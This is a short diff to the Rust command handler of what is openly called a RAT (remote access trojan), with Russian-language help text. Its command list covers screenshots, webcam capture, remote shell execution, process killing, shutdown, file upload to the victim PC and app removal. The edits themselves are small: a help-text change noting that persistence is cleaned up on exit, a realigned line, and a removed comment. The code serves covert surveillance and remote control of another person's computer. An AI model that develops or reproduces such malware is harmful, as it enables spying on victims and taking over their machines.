@@ -23,7 +23,7 @@ pub fn handle_command(client: &Client, text: &str) {
             <code>#kp (#killpid) &lt;pid&gt;</code> — убить PID\n\
             <code>#sd (#shutdown)</code> — выкл ПК\n\
             <code>#r (#reboot)</code> — ребут\n\
-            <code>#k (#kill)</code> — остановить RAT\n\n\
+            <code>#k (#kill)</code> — остановить RAT (с очисткой персиста)\n\n\
             <b>Слежка:</b>\n\
             <code>#s</code> — скриншот\n\
             <code>#cam</code> — вебка\n\
@@ -39,7 +39,7 @@ pub fn handle_command(client: &Client, text: &str) {
             <b>Загрузка на ПК:</b> просто отправь файл боту (сохр. в C:\\Users\\Public\\)";
             send_message(client, help_msg);
         }
-        "status" | "st" => send_message(client, &get_system_info()),
+        "status" | "st"   => send_message(client, &get_system_info()),
         "cmd" | "c"        => exec::cmd(client, args),
         "exec" | "e"       => exec::exec(client, args),
         "msg" | "m"        => exec::msg(client, args),
@@ -69,7 +69,6 @@ pub fn handle_command(client: &Client, text: &str) {
         "mv" | "ren"       => fs::rename(client, args),
         "apps"             => sys::list_apps(client),
         "uninstall"        => sys::uninstall_app(client, args),
-        // BUGFIX #15: was `_ => {}` — silent swallow. now responds.
         other => {
             let msg = format!("<b>Unknown:</b> <code>{}</code>\nType <code>#help</code> for command list.", other);
             send_message(client, &msg);
